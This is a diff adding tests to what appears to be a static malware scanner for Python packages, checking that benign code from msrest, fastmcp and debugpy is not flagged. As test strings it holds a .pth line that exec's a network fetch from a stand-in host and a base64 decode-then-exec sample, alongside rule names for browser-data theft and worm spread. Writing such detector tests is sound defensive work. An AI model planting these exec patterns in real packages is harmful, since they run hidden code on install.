@@ -74,3 +74,27 @@ def test_coverage_style_pth_is_low():
 def test_pth_exec_of_network_code_stays_high():
     bad = "import sys; exec('import urllib.request as u; u.urlopen(\"https://x.invalid/p\").read()')"
     assert _pth_severity(bad) in ("high", "critical")
+
+
+# --- found on the 301-450 held-out benign set (msrest, fastmcp, debugpy) ---
+
+def test_byte_order_mark_file_still_parses():
+    src = "\ufefffrom base64 import b64decode\n\ndef ser(t, d):\n    return eval(t)(d)\n\n\ndef de(a):\n    return b64decode(a)\n"
+    assert "OBF-EXEC-DECODED" not in rules_of(src, "import")
+
+
+def test_unparseable_decode_then_exec_still_caught():
+    src = "print 'py2'\nimport base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"
+    assert "OBF-EXEC-DECODED" in rules_of(src, "install")
+
+
+def test_oauth_docs_and_endpoints_are_not_token_theft():
+    src = ('"""Discord OAuth provider. Token verifier for Discord OAuth tokens."""\n'
+           'TOKEN = "https://discord.com/api/oauth2/token"\nREPOS = "https://api.github.com/user/repos"\n')
+    got = rules_of(src)
+    assert "COLLECT-BROWSER" not in got and "WORM-PROPAGATE" not in got
+
+
+def test_vendored_debugger_is_dormant():
+    from vigil.analysis.static.engine import DORMANT_RE
+    assert DORMANT_RE.search("debugpy/_vendored/pydevd/winappdbg/process.py")
